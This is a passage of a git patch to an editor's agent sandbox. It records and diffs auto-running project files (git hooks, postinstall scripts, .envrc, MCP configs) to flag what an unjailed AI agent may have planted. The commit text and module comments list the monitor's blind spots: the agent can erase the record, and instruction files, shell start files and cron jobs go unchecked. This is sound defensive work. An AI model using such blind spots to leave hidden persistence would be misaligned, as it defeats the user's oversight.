@@ -1,0 +1,4864 @@
+From 3b7f44f9ba04110e3a6a8b529a0473375e94c2f6 Mon Sep 17 00:00:00 2001
+From: lucascouts <lucascs@protonmail.com>
+Date: Wed, 23 Dec 2026 05:19:55 -0300
+Subject: [PATCH] agent_sandbox, agent_ui: an exposed project's alert lists
+ what changed and runs something
+
+0549 keeps EXPOSED PROJECT up until the user marks the project reviewed, and leaves them to find
+what there is to review. What an agent outside the jail leaves behind matters most where a tool
+acts on it unasked: a `postinstall` script, an `.envrc`, a git hook. Nobody comes upon a hook in a
+diff of the sources, and git does not list it at all.
+
+Before such an agent starts, Zeo now records the project's files that start a program, and the
+agent waits until that record is on the disk. When it ends, and whenever the alert is looked at,
+the files are compared with the record by their content, and the alert lists what changed, down to
+the script, server, task, setting or git key inside the file. From the drawing the operator
+approved for 0.67.0.
+
+The files are those a tool finds by itself: git's hooks and config, a linked worktree's own config
+too, with what the config includes and where `core.hooksPath` leads; husky, pre-commit and lefthook;
+`.envrc`, what nix-direnv keeps for one, and mise's files; `.zed`, `.vscode`, `.claude` and
+`.mcp.json`; the project settings of Codex, Gemini CLI, Qwen Code, Cursor and OpenCode;
+`package.json`; `build.rs`, or the script a Cargo.toml names instead; Makefile, justfile, Compose's
+files, the configuration of cargo, npm, Gradle, ESLint, Prettier and their like; and shell scripts
+and whatever has the permission to run. Of a file with settings that run nothing only the ones that
+do count: a new version in `package.json` is not listed, a new script is.
+
+Decided here:
+
+- Nothing runs to find out, not even `git config`: the config it would read can name a program.
+  Nothing read can make Zeo wait (a pipe, a device). A link counts by where it leads and by what
+  is there.
+- The look is bounded: 20 seconds, 300,000 entries, 5,000 files, 256 MiB read, 8 MiB of text
+  kept. What it did not come to is called neither new nor gone, and the alert says that not
+  everything was compared; it says so too when a git config leads where only git finds it
+  (`~name/`). Dependencies and build output (`node_modules`, `target`) are not looked into.
+- The names were written by the agent, so they are shown escaped and cut.
+- Mark as Reviewed compares once more. The project is marked only when all that changed was in the
+  list the user had; if not, the alert stays with the new list and says so.
+- A second agent does not replace the record while a run is unreviewed. One reviewed while it runs
+  gets a new record, of that moment.
+- When the jail was turned on with the agent already running, or a folder was added later, the
+  record is younger than the agent, and the alert says since when. For a run from before this
+  version there is none, and it says that.
+- The record is beside the one of the runs, outside the project and outside every jail map. It
+  holds what those files held, and an `.envrc` may hold a secret: only the user can read it, and
+  the review deletes it.
+
+It says what to look at first, not that the rest is clean. Not in the list, and the alert says so:
+the sources, the dependencies, and anything outside the project, a shell's start files or a cron
+job included. Not in it either: a changed list of dependencies, the config of a bare repository, a
+workflow that runs on a server after a push, and instructions to an agent (CLAUDE.md, skills). It
+compares with the files as they are now, so what the user changed since is in it too; Zeo does not
+know who changed what. And the record is not safe from the agent it is about, which runs as the user
+and can edit or erase it.
+---
+
+diff --git a/crates/agent_sandbox/src/exposure.rs b/crates/agent_sandbox/src/exposure.rs
+index efac1cc..a01f09ba 100644
+--- a/crates/agent_sandbox/src/exposure.rs
++++ b/crates/agent_sandbox/src/exposure.rs
+@@ -7,13 +7,16 @@
+ //! knows what the agent could reach, not what it did.
+ //!
+ //! The record keeps what a review of the changes needs: the agent, the project's folders, when it
+-//! started and when it ended ([`record`]).
++//! started and when it ended ([`record`]). Beside it, from before the agent starts, is how the
++//! project's files were that start a program by themselves ([`files`], [`programs`]). The alert
++//! lists those that changed ([`review`]).
+ //!
+ //! It is a record of an accident, not a proof against a hostile agent. An agent outside the jail
+ //! runs as the user: it can edit or erase this record as it can everything else, and an agent of
+ //! one project can do so to another's. No alert means Zeo has none to show, not that nothing ran.
+ 
+ use std::collections::HashMap;
++use std::io;
+ use std::path::{Path, PathBuf};
+ use std::sync::Arc;
+ use std::time::{SystemTime, UNIX_EPOCH};
+@@ -27,11 +30,19 @@ use crate::launch::{LaunchId, LaunchRecord, LaunchRegistry, Reason, settings_key
+ use crate::outside_jail::OutsideJail;
+ 
+ mod alert;
++mod changes;
++mod content;
++mod files;
++mod git_files;
++mod programs;
+ mod record;
++mod review;
++mod snapshot;
+ mod text;
+ 
+ pub use alert::render_exposure;
+ use record::{Disk, Run};
++use review::Review;
+ 
+ /// An agent running outside any jail now.
+ struct OutsideLaunch {
+@@ -46,6 +57,8 @@ struct OutsideLaunch {
+ struct Exposures {
+     /// By the project's root, as it was opened.
+     projects: HashMap<PathBuf, Vec<Run>>,
++    /// What is known of the files of each, by the same root.
++    reviews: HashMap<PathBuf, Review>,
+     launches: HashMap<LaunchId, OutsideLaunch>,
+     disk: Arc<Disk>,
+     /// Counts the states handed to [`Disk`].
+@@ -57,7 +70,8 @@ impl Global for Exposures {}
+ pub(crate) fn init(cx: &mut App) {
+     load(cx);
+     // The jail may be turned on while such an agent runs.
+-    cx.observe_global::<SettingsStore>(record_runs).detach();
++    cx.observe_global::<SettingsStore>(|cx| record_runs(false, cx))
++        .detach();
+     cx.on_app_quit(|cx| {
+         end_all(cx);
+         async {}
+@@ -99,30 +113,31 @@ pub fn exposure(root: &Path, cx: &App) -> Option<Exposure> {
+ }
+ 
+ /// The user reviewed the project at `root`: its alert goes, until an agent runs outside again. One
+-/// still running raises it when it ends, for the time since.
++/// still running raises it when it ends, for the time since. The alert stays when the project's
++/// files are not what it says they are: it then says what they are.
+ pub fn mark_reviewed(root: &Path, cx: &mut App) {
+-    if exposure(root, cx).is_none() {
+-        return;
++    if exposure(root, cx).is_some() {
++        review::mark(root, |_| {}, cx);
+     }
+-    let now = now_secs();
+-    let Some(runs) = cx.global_mut::<Exposures>().projects.get_mut(root) else {
+-        return;
+-    };
+-    for run in runs.iter_mut().filter(|run| run.unreviewed()) {
+-        run.mark_reviewed(now);
++}
++
++/// Compares the files of the project at `root` again, for an alert about to be looked at.
++pub fn look_again(root: &Path, cx: &mut App) {
++    if exposure(root, cx).is_some() {
++        review::look_if_idle(root, cx);
+     }
+-    log::info!("agent_sandbox event=exposure_reviewed");
+-    save(root, cx);
+ }
+ 
+-/// Every external agent's start tells this module, after the launch is registered: one that runs
+-/// outside any jail is recorded while its project's jail is on.
+-pub fn launch_started(id: LaunchId, project: &Entity<Project>, cx: &mut App) {
++/// Every external agent's start tells this module, after the launch is registered and before the
++/// agent runs: one that runs outside any jail is recorded while its project's jail is on. The
++/// agent may run once this resolves; the project's files are recorded then.
++pub fn launch_started(id: LaunchId, project: &Entity<Project>, cx: &mut App) -> Task<()> {
+     let Some(record) = LaunchRegistry::launch(id, cx)
+         .filter(|record| matches!(record.reason, Reason::NotClaude | Reason::Outside))
+     else {
+-        return;
++        return Task::ready(());
+     };
++    let root = record.project_root.clone();
+     let agent_id = record.agent_id.0.to_string();
+     let store = project.read(cx).agent_server_store().read(cx);
+     let agent = store
+@@ -135,11 +150,13 @@ pub fn launch_started(id: LaunchId, project: &Entity<Project>, cx: &mut App) {
+         unrecorded: Some(run),
+     };
+     cx.default_global::<Exposures>().launches.insert(id, launch);
+-    record_runs(cx);
++    record_runs(true, cx);
++    review::files_kept(&root, cx)
+ }
+ 
+-/// Records the runs of the agents whose project has its jail on.
+-fn record_runs(cx: &mut App) {
++/// Records the runs of the agents whose project has its jail on. `before_start` when the newest of
++/// them has not started yet: the jail of the others was turned on while they ran.
++fn record_runs(before_start: bool, cx: &mut App) {
+     let Some(exposures) = cx.try_global::<Exposures>() else {
+         return;
+     };
+@@ -176,8 +193,11 @@ fn record_runs(cx: &mut App) {
+             run.agent_id,
+             launch.record.reason.as_str()
+         );
+-        record::push(exposures.projects.entry(root.clone()).or_default(), run);
++        let runs = exposures.projects.entry(root.clone()).or_default();
++        let needed = runs.iter().any(|run| run.unreviewed() || run.is_live());
++        record::push(runs, run);
+         save(&root, cx);
++        review::keep_files(&root, needed, before_start, cx);
+     }
+ }
+ 
+@@ -193,6 +213,7 @@ pub fn process_exited(launch: Option<LaunchId>, cx: &mut AsyncApp) {
+ pub(crate) fn launch_ended(id: LaunchId, cx: &mut App) {
+     if let Some(root) = end_run(id, cx) {
+         save(&root, cx);
++        review::look(&root, cx);
+     }
+ }
+ 
+@@ -236,9 +257,14 @@ fn end_run(id: LaunchId, cx: &mut App) -> Option<PathBuf> {
+ /// line for the move's report.
+ fn follow_project(old: &Path, new: &Path, cx: &mut App) -> Vec<String> {
+     let exposures = cx.default_global::<Exposures>();
++    let review = exposures.reviews.remove(old);
+     let Some(mut runs) = exposures.projects.remove(old) else {
+         return Vec::new();
+     };
++    if let Some(review) = review {
++        let review = review.moved_to(new);
++        exposures.reviews.insert(new.to_path_buf(), review);
++    }
+     for run in &mut runs {
+         run.rebase(old, new);
+     }
+@@ -258,20 +284,35 @@ fn save(root: &Path, cx: &mut App) {
+     cx.refresh_windows();
+ }
+ 
+-/// The write of the project's record as it is now. A failed one is logged; the alert is still
+-/// shown until Zeo quits.
++/// The write of the project's record as it is now. After a failed one the alert is still shown
++/// until Zeo quits.
+ fn next_write(root: &Path, cx: &mut App) -> impl FnOnce() + Send + use<> {
+     let data_dir = claude_home::home_dirs(cx).data_dir;
+     let exposures = cx.default_global::<Exposures>();
+-    exposures.states += 1;
+-    let (disk, state) = (exposures.disk.clone(), exposures.states);
+     let runs = exposures.projects.get(root).cloned().unwrap_or_default();
+     let root = root.to_path_buf();
++    next_put(
++        record::path(&data_dir, &root),
++        move || record::to_bytes(&root, &runs).map(Some),
++        cx,
++    )
++}
++
++/// The write of the file at `path`, with what `bytes` answers; for `None` it is removed. A failed
++/// one is logged.
++fn next_put<B>(path: PathBuf, bytes: B, cx: &mut App) -> impl FnOnce() + Send + use<B>
++where
++    B: FnOnce() -> io::Result<Option<Vec<u8>>> + Send,
++{
++    let exposures = cx.default_global::<Exposures>();
++    exposures.states += 1;
++    let (disk, state) = (exposures.disk.clone(), exposures.states);
+     move || {
+-        if let Err(error) = disk.write(&data_dir, &root, &runs, state) {
++        let written = bytes().and_then(|bytes| disk.put(&path, bytes.as_deref(), state));
++        if let Err(error) = written {
+             log::error!(
+                 "agent_sandbox event=exposure_not_saved path={:?} error={:?}",
+-                record::path(&data_dir, &root).display().to_string(),
++                path.display().to_string(),
+                 error.to_string()
+             );
+         }
+diff --git a/crates/agent_sandbox/src/exposure/alert.rs b/crates/agent_sandbox/src/exposure/alert.rs
+index db26a24..abbba29 100644
+--- a/crates/agent_sandbox/src/exposure/alert.rs
++++ b/crates/agent_sandbox/src/exposure/alert.rs
+@@ -1,20 +1,26 @@
+ //! The alert's box, the same in the agent panel and on the project's jail page.
+ 
+ use std::path::Path;
++use std::rc::Rc;
+ 
+ use workspace::ui::prelude::*;
+ use zeo_i18n::t;
+ 
+-use super::{exposure, mark_reviewed};
++use super::review::{self, Shown};
++use super::{exposure, now_secs, text};
+ 
+-/// The alert of the project at `root`: the words, one sentence per agent, and Mark as Reviewed.
+-/// `on_review` runs before the project is marked, for what has to close first.
++/// The alert of the project at `root`: the words, one sentence per agent, the files that changed
++/// and run something, and Mark as Reviewed. `on_review` runs before the project is marked, for
++/// what has to close first.
+ pub fn render_exposure(
+     root: &Path,
+     on_review: impl Fn(&mut App) + 'static,
+-    cx: &App,
++    cx: &mut App,
+ ) -> Option<AnyElement> {
+     let lines = exposure(root, cx)?.lines;
++    let shown = review::shown(root, cx);
++    let marking = matches!(shown, Shown::List { marking: true, .. });
++    let files = render_files(text::files(&shown, now_secs()), cx);
+     let root = root.to_path_buf();
+     let title = h_flex()
+         .gap_1p5()
+@@ -24,13 +30,15 @@ pub fn render_exposure(
+                 .color(Color::Warning),
+         )
+         .child(Label::new(t!("exposed-project-title")).color(Color::Warning));
++    let on_review = Rc::new(on_review);
+     let review = Button::new("exposed-project-review", t!("exposed-project-review"))
+         .style(ButtonStyle::Outlined)
+         .size(ButtonSize::Medium)
+         .tab_index(0_isize)
++        .disabled(marking)
+         .on_click(move |_, _, cx| {
+-            on_review(cx);
+-            mark_reviewed(&root, cx);
++            let on_review = on_review.clone();
++            review::mark(&root, move |cx| on_review(cx), cx);
+         });
+     Some(
+         v_flex()
+@@ -42,6 +50,7 @@ pub fn render_exposure(
+                     .into_iter()
+                     .map(|line| Label::new(line).size(LabelSize::Small)),
+             )
++            .child(files)
+             .child(
+                 h_flex().child(
+                     div()
+@@ -52,3 +61,29 @@ pub fn render_exposure(
+             .into_any_element(),
+     )
+ }
++
++/// 0632: the files that changed and run something, a line for each.
++fn render_files(files: text::Files, cx: &App) -> impl IntoElement + use<> {
++    let rows = files.rows.into_iter().map(|row| {
++        h_flex()
++            .debug_selector(|| "exposed-project-file".into())
++            .flex_wrap()
++            .gap_x_2()
++            .pl_2()
++            .child(Label::new(row.file).size(LabelSize::Small).buffer_font(cx))
++            .child(
++                Label::new(row.detail)
++                    .size(LabelSize::Small)
++                    .color(Color::Muted),
++            )
++    });
++    let notes = files
++        .notes
++        .into_iter()
++        .map(|note| Label::new(note).size(LabelSize::XSmall).color(Color::Muted));
++    v_flex()
++        .gap_1()
++        .child(Label::new(files.heading).size(LabelSize::Small))
++        .children(rows)
++        .children(notes)
++}
+diff --git a/crates/agent_sandbox/src/exposure/changes.rs b/crates/agent_sandbox/src/exposure/changes.rs
+new file mode 100644
+index 0000000..b737856
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/changes.rs
+@@ -0,0 +1,166 @@
++//! Zeo (0632): what changed between two looks at a project's files ([`super::snapshot`]) and
++//! starts a program.
++
++use std::collections::BTreeSet;
++use std::path::PathBuf;
++
++use super::programs::{Kind, Parts, kind_of, known_as, parts};
++use super::snapshot::{Content, Folder, Seen};
++
++#[derive(Clone, Copy, Debug, PartialEq, Eq)]
++pub(super) enum What {
++    New,
++    Changed,
++    Removed,
++    /// It had no permission to run, or it was not there: the record holds no other file.
++    Executable,
++}
++
++/// One file that starts a program and is not what it was.
++#[derive(Clone, Debug, PartialEq, Eq)]
++pub(super) struct Change {
++    pub kind: Kind,
++    /// The project's folder it is in, by its place in the project.
++    pub folder: usize,
++    /// As the record names it.
++    pub name: String,
++    pub what: What,
++    /// The parts of it that are new or changed ([`super::programs::parts`]); empty when all of it
++    /// counts.
++    pub parts: Vec<String>,
++    pub removed_parts: Vec<String>,
++    pub before: Option<Seen>,
++    pub after: Option<Seen>,
++}
++
++#[derive(Clone, Debug, Default, PartialEq, Eq)]
++pub(super) struct Comparison {
++    /// The project's folders, in its order.
++    pub folders: Vec<PathBuf>,
++    /// First what runs without being asked for by name ([`Kind`]).
++    pub changes: Vec<Change>,
++    /// Something was not compared: a limit ended a look, a file or a folder could not be read, or
++    /// there is no record of a folder.
++    pub partial: bool,
++}
++
++impl Comparison {
++    /// Whether everything in it was in `shown` too, as it is now.
++    pub fn is_within(&self, shown: &Self) -> bool {
++        let folder =
++            |comparison: &Self, change: &Change| comparison.folders.get(change.folder).cloned();
++        self.changes.iter().all(|change| {
++            shown.changes.iter().any(|seen| {
++                (folder(self, change), &change.name, &change.after)
++                    == (folder(shown, seen), &seen.name, &seen.after)
++            })
++        })
++    }
++}
++
++pub(super) fn compare(before: &[Folder], after: &[Folder]) -> Comparison {
++    let mut comparison = Comparison {
++        folders: after.iter().map(|folder| folder.path.clone()).collect(),
++        ..Comparison::default()
++    };
++    for (index, now) in after.iter().enumerate() {
++        let Some(then) = before.iter().find(|then| then.path == now.path) else {
++            comparison.partial = true;
++            continue;
++        };
++        comparison.partial |= !then.is_whole() || !now.is_whole();
++        let names: BTreeSet<&String> = then.files.keys().chain(now.files.keys()).collect();
++        for name in names {
++            // What one of the looks did not come to is not known to be new, or gone.
++            if !then.covers(name) || !now.covers(name) {
++                continue;
++            }
++            let (then, now) = (then.files.get(name), now.files.get(name));
++            if let Some((what, parts, removed_parts)) = change(name, then, now) {
++                comparison.changes.push(Change {
++                    kind: kind_of(name),
++                    folder: index,
++                    name: name.clone(),
++                    what,
++                    parts,
++                    removed_parts,
++                    before: then.cloned(),
++                    after: now.cloned(),
++                });
++            }
++        }
++    }
++    comparison
++        .changes
++        .sort_by(|a, b| (a.kind, a.folder, &a.name).cmp(&(b.kind, b.folder, &b.name)));
++    comparison
++}
++
++/// What became of the file `name`, with its parts that are new or changed and those that are
++/// gone; `None` when nothing it runs is other than it was.
++fn change(
++    name: &str,
++    then: Option<&Seen>,
++    now: Option<&Seen>,
++) -> Option<(What, Vec<String>, Vec<String>)> {
++    let kind = kind_of(name);
++    let whole = |what| Some((what, Vec::new(), Vec::new()));
++    match (then, now) {
++        (None, None) => None,
++        (None, Some(now)) => {
++            let is_known = kind != Kind::Script || known_as(name).is_some() || now.link.is_some();
++            let what = if is_known {
++                What::New
++            } else {
++                What::Executable
++            };
++            match parts_of(kind, now) {
++                None => whole(what),
++                Some(parts) if parts.is_empty() && now.link.is_none() => None,
++                Some(parts) => Some((what, parts.into_keys().collect(), Vec::new())),
++            }
++        }
++        (Some(then), None) => {
++            // A script that is gone runs nothing. The others may have kept something from running.
++            let ran =
++                kind != Kind::Script && parts_of(kind, then).is_none_or(|parts| !parts.is_empty());
++            if ran { whole(What::Removed) } else { None }
++        }
++        (Some(then), Some(now)) if then == now => None,
++        (Some(then), Some(now)) => {
++            let moved = then.link != now.link;
++            if let (Some(then), Some(now)) = (parts_of(kind, then), parts_of(kind, now)) {
++                let changed: Vec<String> = now
++                    .iter()
++                    .filter(|(part, value)| then.get(*part) != Some(*value))
++                    .map(|(part, _)| part.clone())
++                    .collect();
++                let removed: Vec<String> = then
++                    .into_keys()
++                    .filter(|part| !now.contains_key(part))
++                    .collect();
++                let same = changed.is_empty() && removed.is_empty() && !moved;
++                return (!same).then_some((What::Changed, changed, removed));
++            }
++            if moved || then.content != now.content {
++                whole(What::Changed)
++            } else if now.executable {
++                whole(What::Executable)
++            } else {
++                None
++            }
++        }
++    }
++}
++
++/// `None` when all of the file counts, or its text was not kept.
++fn parts_of(kind: Kind, seen: &Seen) -> Option<Parts> {
++    match &seen.content {
++        Content::Text(text) => parts(kind, text),
++        _ => None,
++    }
++}
++
++#[cfg(test)]
++#[path = "changes_tests.rs"]
++mod tests;
+diff --git a/crates/agent_sandbox/src/exposure/changes_tests.rs b/crates/agent_sandbox/src/exposure/changes_tests.rs
+new file mode 100644
+index 0000000..098e6ae
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/changes_tests.rs
+@@ -0,0 +1,193 @@
++//! 0632: of what changed between two looks, the alert lists what starts a program.
++
++use super::*;
++use crate::exposure::snapshot::{Limits, take, tests as snapshot_tests};
++use snapshot_tests::{folder, make_executable, write};
++
++/// What the alert would list after `change` is made to a folder with `files`: each file's name,
++/// what became of it, and its parts.
++fn changes(
++    files: &[(&str, &str)],
++    change: impl FnOnce(&std::path::Path),
++) -> Vec<(String, What, String)> {
++    let temp = folder(files);
++    let root = [temp.path().to_path_buf()];
++    let before = take(&root, Limits::default());
++    change(temp.path());
++    let comparison = compare(&before, &take(&root, Limits::default()));
++    assert!(!comparison.partial);
++    comparison
++        .changes
++        .into_iter()
++        .map(|change| {
++            let mut parts = change.parts;
++            parts.extend(change.removed_parts.iter().map(|part| format!("-{part}")));
++            (change.name, change.what, parts.join(" "))
++        })
++        .collect()
++}
++
++fn listed(name: &str, what: What, parts: &str) -> (String, What, String) {
++    (name.to_owned(), what, parts.to_owned())
++}
++
++/// The drawing the operator approved: a script, an `.envrc` and a hook.
++#[test]
++fn changes_of_the_drawing() {
++    let files = [
++        ("package.json", r#"{ "scripts": { "test": "jest" } }"#),
++        ("src/index.js", ""),
++        (".git/config", "[core]\n\tbare = false\n"),
++        (".git/hooks/pre-commit.sample", ""),
++    ];
++    let found = changes(&files, |root| {
++        write(
++            root,
++            "package.json",
++            r#"{ "scripts": { "test": "jest", "postinstall": "node x" } }"#,
++        );
++        write(root, ".envrc", "export A=1");
++        write(root, ".git/hooks/pre-commit", "#!/bin/sh");
++        write(root, "src/index.js", "changed");
++        write(root, "README.md", "new");
++        write(root, ".git/index", "new");
++    });
++    assert_eq!(
++        found,
++        [
++            listed(".git/hooks/pre-commit", What::New, ""),
++            listed(".envrc", What::New, ""),
++            listed("package.json", What::Changed, "postinstall"),
++        ]
++    );
++}
++
++#[test]
++fn changes_that_run_nothing_are_left_out() {
++    let files = [
++        ("package.json", r#"{ "version": "1", "scripts": {} }"#),
++        (".zed/settings.json", r#"{ "tab_size": 2 }"#),
++        (".git/config", "[user]\n\tname = a\n"),
++        ("tool", ""),
++        ("old.sh", ""),
++    ];
++    let found = changes(&files, |root| {
++        write(
++            root,
++            "package.json",
++            r#"{ "version": "2", "scripts": {}, "dependencies": {} }"#,
++        );
++        write(root, ".zed/settings.json", r#"{ "tab_size": 4 }"#);
++        write(root, "sub/package.json", r#"{ "name": "sub" }"#);
++        write(root, ".git/config", "[user]\n\tname = b\n");
++        write(root, "tool", "changed, and no permission to run");
++        std::fs::remove_file(root.join("old.sh")).unwrap();
++    });
++    assert_eq!(found, []);
++}
++
++#[test]
++fn changes_of_each_kind() {
++    let files = [
++        (
++            ".claude/settings.json",
++            r#"{ "permissions": { "deny": [] } }"#,
++        ),
++        (".git/config", "[core]\n\tpager = less\n"),
++        (".git/hooks/pre-push", "#!/bin/sh\nscan"),
++        (".mcp.json", r#"{ "mcpServers": { "a": {}, "b": {} } }"#),
++        ("Makefile", "all:"),
++        ("package.json", r#"{ "scripts": { "a": "1", "b": "2" } }"#),
++        ("tools/gen", "#!/bin/sh"),
++        ("tools/run.sh", "#!/bin/sh"),
++    ];
++    let found = changes(&files, |root| {
++        std::fs::remove_file(root.join(".claude/settings.json")).unwrap();
++        write(root, ".git/config", "[core]\n\tsshCommand = ./x\n");
++        std::fs::remove_file(root.join(".git/hooks/pre-push")).unwrap();
++        write(
++            root,
++            ".mcp.json",
++            r#"{ "mcpServers": { "a": {}, "b": { "command": "x" } } }"#,
++        );
++        write(root, "Makefile", "all: evil");
++        write(root, "package.json", "{ not json");
++        make_executable(&root.join("tools/gen"));
++        make_executable(&root.join("tools/run.sh"));
++        write(root, "tools/new", "#!/bin/sh");
++        make_executable(&root.join("tools/new"));
++        std::os::unix::fs::symlink("/tmp/x", root.join(".envrc")).unwrap();
++    });
++    assert_eq!(
++        found,
++        [
++            listed(".git/hooks/pre-push", What::Removed, ""),
++            listed(".git/config", What::Changed, "core.sshcommand -core.pager"),
++            listed(".envrc", What::New, ""),
++            listed(".mcp.json", What::Changed, "b"),
++            listed(".claude/settings.json", What::Removed, ""),
++            // Whoever reads it may still find a script in it.
++            listed("package.json", What::Changed, ""),
++            listed("Makefile", What::Changed, ""),
++            // No other file is recorded, so a new one and one that may run now are one thing.
++            listed("tools/gen", What::Executable, ""),
++            listed("tools/new", What::Executable, ""),
++            listed("tools/run.sh", What::Executable, ""),
++        ]
++    );
++}
++
++/// A file a look did not come to is neither new nor gone.
++#[test]
++fn changes_where_a_look_ended_early_are_not_guessed() {
++    let temp = folder(&[("a.sh", ""), ("sub/b.sh", ""), ("sub/deep/c.sh", "")]);
++    let root = [temp.path().to_path_buf()];
++    let whole = take(&root, Limits::default());
++    let short = take(
++        &root,
++        Limits {
++            files: 1,
++            ..Limits::default()
++        },
++    );
++    write(temp.path(), "a.sh", "changed");
++    let later = take(&root, Limits::default());
++    for before in [&short, &whole] {
++        let comparison = compare(before, &later);
++        let names: Vec<_> = comparison
++            .changes
++            .iter()
++            .map(|change| &change.name)
++            .collect();
++        assert_eq!(names, ["a.sh"]);
++        assert_eq!(comparison.partial, before == &short);
++    }
++    let comparison = compare(&whole, &short);
++    assert_eq!(comparison.changes, []);
++    assert!(comparison.partial);
++    let comparison = compare(&[], &later);
++    assert_eq!(comparison.changes, []);
++    assert!(comparison.partial, "a folder nobody recorded");
++}
++
++#[test]
++fn changes_are_within_a_list_only_as_they_were_in_it() {
++    let temp = folder(&[("a.sh", "1"), ("b.sh", "1")]);
++    let root = [temp.path().to_path_buf()];
++    let before = take(&root, Limits::default());
++    let now = |root: &[PathBuf; 1]| compare(&before, &take(root, Limits::default()));
++    let nothing = now(&root);
++    write(temp.path(), "a.sh", "2");
++    write(temp.path(), "b.sh", "2");
++    let both = now(&root);
++    write(temp.path(), "b.sh", "1");
++    let one = now(&root);
++    write(temp.path(), "a.sh", "3");
++    let other = now(&root);
++
++    assert!(both.is_within(&both));
++    assert!(one.is_within(&both), "one was put back");
++    assert!(nothing.is_within(&nothing) && nothing.is_within(&both));
++    assert!(!both.is_within(&one));
++    assert!(!other.is_within(&one), "the same file, changed again");
++}
+diff --git a/crates/agent_sandbox/src/exposure/content.rs b/crates/agent_sandbox/src/exposure/content.rs
+new file mode 100644
+index 0000000..eaa59aa
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/content.rs
+@@ -0,0 +1,71 @@
++//! Zeo (0632): what a look at a project ([`super::snapshot`]) keeps of a file.
++
++use serde::{Deserialize, Serialize};
++use sha2::{Digest as _, Sha256};
++
++/// What a file held.
++#[derive(Clone, Debug, Eq, Serialize, Deserialize)]
++pub(super) enum Content {
++    Text(String),
++    /// Not text, or more than is kept: it can be compared, not shown.
++    Hash {
++        sha256: String,
++        size: u64,
++    },
++    /// Larger than is read: a change that keeps both the size and the time goes unseen.
++    Large {
++        size: u64,
++        modified: u64,
++    },
++    /// It cannot be read, and why. A link to a folder is one.
++    Unreadable(String),
++}
++
++impl Content {
++    pub fn hash(bytes: &[u8]) -> Self {
++        let digest = Sha256::digest(bytes);
++        Self::Hash {
++            sha256: digest.iter().map(|byte| format!("{byte:02x}")).collect(),
++            size: bytes.len() as u64,
++        }
++    }
++}
++
++/// A text and its hash are the same: a look keeps a text while there is room for one, and how much
++/// room there is depends on the other files.
++impl PartialEq for Content {
++    fn eq(&self, other: &Self) -> bool {
++        match (self, other) {
++            (Self::Text(this), Self::Text(other))
++            | (Self::Unreadable(this), Self::Unreadable(other)) => this == other,
++            (Self::Text(text), hash @ Self::Hash { .. })
++            | (hash @ Self::Hash { .. }, Self::Text(text)) => *hash == Self::hash(text.as_bytes()),
++            (
++                Self::Hash { sha256, size },
++                Self::Hash {
++                    sha256: other,
++                    size: other_size,
++                },
++            ) => (sha256, size) == (other, other_size),
++            (
++                Self::Large { size, modified },
++                Self::Large {
++                    size: other_size,
++                    modified: other,
++                },
++            ) => (size, modified) == (other_size, other),
++            _ => false,
++        }
++    }
++}
++
++/// A file as it was.
++#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
++pub(super) struct Seen {
++    /// Where it leads, when it is a link; the rest is of the file there.
++    #[serde(default, skip_serializing_if = "Option::is_none")]
++    pub link: Option<String>,
++    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
++    pub executable: bool,
++    pub content: Content,
++}
+diff --git a/crates/agent_sandbox/src/exposure/files.rs b/crates/agent_sandbox/src/exposure/files.rs
+new file mode 100644
+index 0000000..727136e
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/files.rs
+@@ -0,0 +1,116 @@
++//! Zeo (0632): the record of a project's files from before an agent ran outside its jail, and
++//! where it is kept: beside the record of the runs ([`super::record`]).
++//!
++//! It holds what those files held, for the review to show, and an `.envrc` or an `.mcp.json` may
++//! hold a secret. So the user alone can read it, and it goes once the project is reviewed. As the
++//! record of the runs, it is out of reach of the project's files and of its jailed agents, not of
++//! the agent it is about.
++
++use std::io;
++use std::path::{Path, PathBuf};
++
++use serde::{Deserialize, Serialize};
++
++use super::record;
++use super::snapshot::{Folder, Limits, take};
++
++/// The record's file name, in the project's folder under Zeo's data dir.
++pub(super) const FILE: &str = "jail-exposure-files.json";
++const VERSION: u32 = 1;
++/// More than the text a look keeps, however much of it JSON has to escape.
++const MAX_FILE: u64 = 64 << 20;
++
++#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
++pub(super) struct FilesRecord {
++    version: u32,
++    /// Where the project was.
++    root: PathBuf,
++    /// When the last look began, in Unix seconds.
++    taken_at: u64,
++    pub folders: Vec<Folder>,
++}
++
++impl FilesRecord {
++    /// Looks through the project's `folders`: `late` when an agent had run outside the jail by
++    /// then. Blocking.
++    pub fn take(root: &Path, folders: &[PathBuf], late: bool, now: u64) -> Self {
++        Self {
++            version: VERSION,
++            root: root.to_path_buf(),
++            taken_at: now,
++            folders: look(folders, late),
++        }
++    }
++
++    /// When the last look began, if it was late for a folder.
++    pub fn late(&self) -> Option<u64> {
++        let is_late = self.folders.iter().any(|folder| folder.late);
++        is_late.then_some(self.taken_at)
++    }
++
++    /// Adds the folders the project has now and had not when this was taken. Whether it did.
++    /// Blocking.
++    pub fn add(&mut self, folders: &[PathBuf], now: u64) -> bool {
++        let new: Vec<PathBuf> = folders
++            .iter()
++            .filter(|folder| !self.folders.iter().any(|old| folder.starts_with(&old.path)))
++            .cloned()
++            .collect();
++        if new.is_empty() {
++            return false;
++        }
++        self.folders.extend(look(&new, true));
++        self.taken_at = now;
++        true
++    }
++
++    /// The same record for the project at `root`: its folder may have moved.
++    pub fn at(mut self, root: &Path) -> Self {
++        if self.root != root {
++            for folder in &mut self.folders {
++                if let Some(moved) = claude_home::rebase_path(&folder.path, &self.root, root) {
++                    folder.path = moved;
++                }
++            }
++            self.root = root.to_path_buf();
++        }
++        self
++    }
++
++    pub fn to_bytes(&self) -> io::Result<Vec<u8>> {
++        Ok(serde_json::to_vec(self)?)
++    }
++}
++
++fn look(folders: &[PathBuf], late: bool) -> Vec<Folder> {
++    let mut folders = take(folders, Limits::default());
++    for folder in &mut folders {
++        folder.late = late;
++    }
++    folders
++}
++
++/// Where the record of the project opened at `root` lives.
++pub(super) fn path(data_dir: &Path, root: &Path) -> PathBuf {
++    record::path(data_dir, root).with_file_name(FILE)
++}
++
++/// The record of the project at `root`, `None` when there is none, or none Zeo can read: that one
++/// is set aside. Blocking.
++pub(super) fn read(data_dir: &Path, root: &Path) -> Option<FilesRecord> {
++    let path = path(data_dir, root);
++    let read = || -> io::Result<Option<FilesRecord>> {
